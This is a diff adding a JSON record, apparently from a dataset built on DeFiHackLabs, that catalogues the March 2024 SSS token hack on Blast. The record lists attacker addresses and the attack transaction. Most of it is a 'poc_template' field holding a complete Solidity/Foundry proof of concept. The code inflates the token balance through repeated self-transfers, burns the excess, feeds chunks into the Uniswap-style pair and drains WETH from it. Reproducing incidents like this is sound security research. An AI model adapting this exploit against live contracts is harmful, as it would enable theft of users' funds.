@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240301_sss",
+  "slug": "sss_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "SSS",
+  "attack_date": "2024-03-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "SSS - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.13;\n\nimport \"../basetest.sol\";\nimport \"./../interface.sol\";\n// @KeyInfo - Total Lost: $4.8M\n// Attacker: 0x6a89a8C67B5066D59BF4D81d59f70C3976faCd0A\n// Attack Contract: 0xDed85d83Bf06069c0bD5AA792234b5015D5410A9\n// Vulnerable Contract: 0xdfDCdbC789b56F99B0d0692d14DBC61906D9Deed\n// Attack Tx: https://blastscan.io/tx/0x62e6b906bb5aafdc57c72cd13e20a18d2de3a4a757cd2f24fde6003ce5c9f2c6\n\n// @Analyses\n// https://twitter.com/SSS_HQ/status/1771054306520867242\n// https://twitter.com/dot_pengun/status/1770989208125272481\n\ninterface ISSS is IERC20 {\n    function maxAmountPerTx() external view returns (uint256);\n    function burn(\n        uint256\n    ) external;\n}\n\ncontract SSSExploit is BaseTestWithBalanceLog {\n    address private constant POOL = 0x92F32553cC465583d432846955198F0DDcBcafA1;\n    IWETH private constant WETH = IWETH(payable(0x4300000000000000000000000000000000000004));\n    ISSS private constant SSS = ISSS(0xdfDCdbC789b56F99B0d0692d14DBC61906D9Deed);\n    Uni_Router_V2 private constant ROUTER_V2 = Uni_Router_V2(0x98994a9A7a2570367554589189dC9772241650f6);\n    Uni_Pair_V2 private sssPool = Uni_Pair_V2(POOL);\n\n    uint256 ethFlashAmt = 1 ether;\n    uint256 expectedETHAfter = 1393.20696066122859944 ether;\n\n    function setUp() public {\n        vm.createSelectFork(\"blast\", 1_110_245);\n        WETH.approve(address(ROUTER_V2), type(uint256).max);\n        SSS.approve(address(ROUTER_V2), type(uint256).max);\n        fundingToken = address(WETH);\n    }\n\n    function getPath(\n        bool buy\n    ) internal view returns (address[] memory path) {\n        path = new address[](2);\n        path[0] = buy ? address(WETH) : address(SSS);\n        path[1] = buy ? address(SSS) : address(WETH);\n    }\n\n    function testExploit() public balanceLog {\n        //Emulate flashloan here with deal\n        vm.deal(address(this), 0);\n        vm.deal(address(this), ethFlashAmt);\n        WETH.deposit{value: ethFlashAmt}();\n\n        //Buy 1 eth of tokens\n        ROUTER_V2.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            ethFlashAmt, 0, getPath(true), address(this), block.timestamp\n        );\n\n        //Transfer to self until balance reaches target bal\n        uint256 targetBal = ROUTER_V2.getAmountsIn(WETH.balanceOf(POOL) - 29.5 ether, getPath(false))[0];\n        while (SSS.balanceOf(address(this)) < targetBal) {\n            SSS.transfer(address(this), SSS.balanceOf(address(this)));\n        }\n\n        //Burn excess tokens above target to avoid OVERFLOW error on swap on pair\n        SSS.burn(SSS.balanceOf(address(this)) - targetBal);\n        assertEq(SSS.balanceOf(address(this)), targetBal, \"we exceeded target\");\n\n        //Send balance of tokens to pair to swap in a loop,to avoid multiple swap calls\n        uint256 tokensLeft = targetBal;\n        uint256 maxAmountPerTx = SSS.maxAmountPerTx();\n        uint256 SBalBeforeOnPair = SSS.balanceOf(POOL);\n        while (tokensLeft > 0) {\n            uint256 toSell = tokensLeft > maxAmountPerTx ? maxAmountPerTx - 1 : tokensLeft;\n            SSS.transfer(POOL, toSell);\n            tokensLeft -= toSell;\n        }\n\n        //Use swap function in pool to swap to weth\n        uint256 targetETH = ROUTER_V2.getAmountsOut(SSS.balanceOf(POOL) - SBalBeforeOnPair, getPath(false))[1];\n        sssPool.swap(targetETH, 0, address(this), new bytes(0));\n\n        //Emulate paying back flashloan\n        WETH.transfer(address(1), ethFlashAmt);\n\n        assertEq(WETH.balanceOf(address(this)), expectedETHAfter, \"Not expected WETH BAL\");\n        assertEq(SSS.balanceOf(address(this)), 0, \"All SSS tokens didn't get sold\");\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-03/SSS_exp.sol",
+    "is_unlisted": true
+  }
+}
